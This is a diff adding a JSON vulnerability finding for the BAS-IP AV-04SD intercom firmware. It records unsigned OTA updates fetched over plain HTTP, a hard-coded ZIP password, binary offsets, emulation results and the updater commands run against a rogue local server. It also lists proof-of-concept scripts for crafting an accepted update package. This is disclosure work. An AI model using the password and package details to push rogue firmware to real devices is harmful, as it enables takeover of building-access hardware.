@@ -1,0 +1,53 @@
+{
+  "id": "B16-24",
+  "vendor": "BAS-IP",
+  "product": "AV-04SD",
+  "title": "Firmware updates are never signature-checked: OTA metadata and image are fetched over plain HTTP and the update package is protected only by a hard-coded ZIP password and CRC-32",
+  "cwe": "CWE-494 Download of Code Without Integrity or Authenticity Check (with CWE-347, CWE-798, CWE-319)",
+  "cvss31": "7.1 CVSS:3.1/AV:A/AC:H/PR:N/UI:R/S:U/C:H/I:H/A:H",
+  "status": "confirmed",
+  "firmware": {
+    "file": "av-04sd-3.14.2-2026-10-26.img",
+    "version": "3.14.2",
+    "sha256": "e5861be31524656b3a4c9183466fe9301b22a9624de9091fc08bf0c0fbc2cb09",
+    "format": "one CramFS v2 image (24891392 bytes, CRC 0xc4b950e7) + 204-byte trailer, no signature container",
+    "arch": "armel (Android 4.4 / Bionic, Allwinner SoC, DNAKE platform; /dnake application partition)"
+  },
+  "screenshots": [
+    "image/1.png",
+    "image/2.png",
+    "image/3.png",
+    "image/4_emulation.png",
+    "image/5_emulation.png"
+  ],
+  "emulation": {
+    "level": "full_system",
+    "status": "partially_confirmed",
+    "arch": "armel (32-bit ARM EABI5, Bionic) on qemu-system-arm -M virt,highmem=off -cpu cortex-a15, Debian vmlinuz-6.1.0-50-armmp",
+    "command": "bash poc/emu/reproduce.sh  (= poc/unpack_cramfs.py, poc/emu/fetch_deps.sh, poc/craft_ota.py, poc/emu/build_guest.sh, python3 -I poc/emu/run_vm.py --work _work --out _work/out, then over the lab shell: sh /tmp/guest_poc.sh V|A|B|P|S|D i.e. cd /dnake/data && /var/bin/bas_upd check | bas_upd update http://127.0.0.1:8080/version.json)",
+    "observed": "Vendor stack boots unmodified (monitor, desktop, upgrade, dnake_nvs; TCP 80/81/8554/9800 listening; desktop answers GET / with HTTP 200 and the firmware's 1551-byte index.html). bas_upd sha256 unchanged (da26d5e1...). bas_upd check: genuine vendor package av-04sd-3.14.2-ota.img -> 'ver 3.14.2 at 26.10.2026 model: AV-04SD - Panel', exit 34 (no check, same version); attacker package poc-ota.img (ZipCrypto password 'Sheej2hu', declared version 9.99.99, random image member) -> \"check: 'version.json'\" / OK, exit 2; same package with one byte of the image member flipped -> still OK; with one byte of the version.json member flipped -> exit 1, no output; with another password -> exit 1; named poc-ota.bin -> still OK. bas_upd update http://127.0.0.1:8080/version.json (rogue server on guest loopback): prints current and offered version, runs '/dnake/bin/curl --connect-timeout 3 --output /dnake/data/update/poc-ota.img http://127.0.0.1:8080/poc-ota.img', server log shows GET /version.json and GET /poc-ota.img, \"check: 'version.json'\" / OK, exit 2. bas_upd upd-file <package>: check OK, exit 2. The flash step was not reached: no kill_app/burning..., /dev/block/nande unchanged (sha256 = all-zero), vendor processes alive; 47 s after the upd-file attempt the guest rebooted itself.",
+    "screenshots": [
+      "image/4_emulation.png",
+      "image/5_emulation.png"
+    ],
+    "reason": "partially_confirmed: no-signature update chain, plain-HTTP download with the vendor curl, hard-coded ZIP password and acceptance of an attacker-built package were reproduced dynamically with the unmodified vendor updater inside a full-system VM; the flashing of the accepted image to /dev/block/nande could not be reproduced because the updater exits with code 2 right after 'OK' in the lab (reason only logged to Android logcat, which the guest cannot capture; NAND/data-partition stand-ins may miss a board precondition). The MITM position was emulated by an HTTP server on guest loopback. Earlier Codex boot record in emulation_evidence/ is consistent (web UI HTTP 200)."
+  },
+  "notes": "Core evidence: bin/bas_upd (ARM EABI5, Bionic, NDK r16b) .init_array initializer 0x2820-0x2840 passes to the updater object (bl 0x5874) the default OTA URL 'http://192.168.2.251/firmware/version.json' (0x2860), '/dnake/bin/curl --connect-timeout 3' (0x288c), work dir '/dnake/data' (0x28b0), target '/dev/block/nande' (0x28bc), '/dnake' (0x28d0) and ZIP password 'Sheej2hu' (0x28d8); DT_NEEDED only liblog/libc/libm/libstdc++/libdl (no crypto library, no verify symbol). check loop 0x89de-0x8ac2: '.img' member test (literal 0x2c390), open member with the stored password (bl 0x4b64 @0x8a2e), print \"check: '%s'\" (0x8b9c), stream via bl 0x4b7a (CRC-32), 'OK' (0x8c00); errors 'bad archive'/'param error'/'crc error'/'arc error %i'. Burn routine 0x7d0c (called from the upd-file handler 0x94f4 @0x967a): 'kill_app : %i', 'unzOpenCurrentFilePassword error' (0x829c), 'burning...' (0x82c8), 'write: %zd/%zd' (0x82e8), 'unzReadCurrentFile error' (0x82f8). desktop 0xcf0f0-0xcf12c calls bas_upd with argument 'update-nck' (r2 = 0xcf130; bas_upd usage: 'update from file without check file and reboot'). /dnake/bin/version.json url_address = http://cdn.bas-ip.com/firmware/ota/individual-panels/av-04sd/av-04sd-3.14.2-ota.img. The genuine vendor OTA package (24781029 bytes, sha256 387e493505be8cfa4d4799e383a60ec25e6ebc576ac7b9bd79c685251417ed20) is a ZIP of two ZipCrypto/deflate members {version.json, av-04sd-3.14.2-2026-10-26.img}, opens with 'Sheej2hu', and its image member is byte-identical to the audited firmware. upgrade daemon strings: burnin_zip runs 'sh /var/install.sh /dnake/data/udata' as root; burnin_flash writes /dev/block/nanda|nandc|nandd|nande after 'image crc32 error.' test only. CORRECTIONS vs the original analysis report: (1) usage string of update-nck starts at 0x9f78, not 0x9f7a; (2) 'check requires the .img suffix' is not a gate on the package file name - a package named poc-ota.bin passes check with OK; (3) check reads and CRC-checks only the version.json member - a flipped byte in the image member is not noticed, and a wrong password or corrupted version.json makes bas_upd exit with code 1 without printing 'crc error'/'bad archive'; (4) exit codes seen in emulation: 34 = package version not newer than installed (no check), 2 = check finished with OK, 1 = package cannot be opened/parsed; (5) 'Sheej2hu' as the ZIP password and the OTA package layout are now confirmed (the original report had them statically untracked / inferred). NOT re-verified: minimum role for /api/system/firmware/update/file, network reachability of the upgrade daemon sockets, meaning of the 204-byte image trailer. Flash step not reproduced in emulation (see emulation.reason).",
+  "poc": [
+    "poc/unpack_cramfs.py",
+    "poc/craft_ota.py",
+    "poc/elf_thumb_disasm.py",
+    "poc/emu/reproduce.sh",
+    "poc/emu/fetch_deps.sh",
+    "poc/emu/fetch_android.py",
+    "poc/emu/extract_android.py",
+    "poc/emu/build_guest.sh",
+    "poc/emu/init.sh",
+    "poc/emu/run_vm.py",
+    "poc/emu/lab.sh",
+    "poc/emu/guest_poc.sh",
+    "poc/emu/guest_extra.sh",
+    "poc/emu/make_shots.py",
+    "poc/emu/evidence/"
+  ]
+}
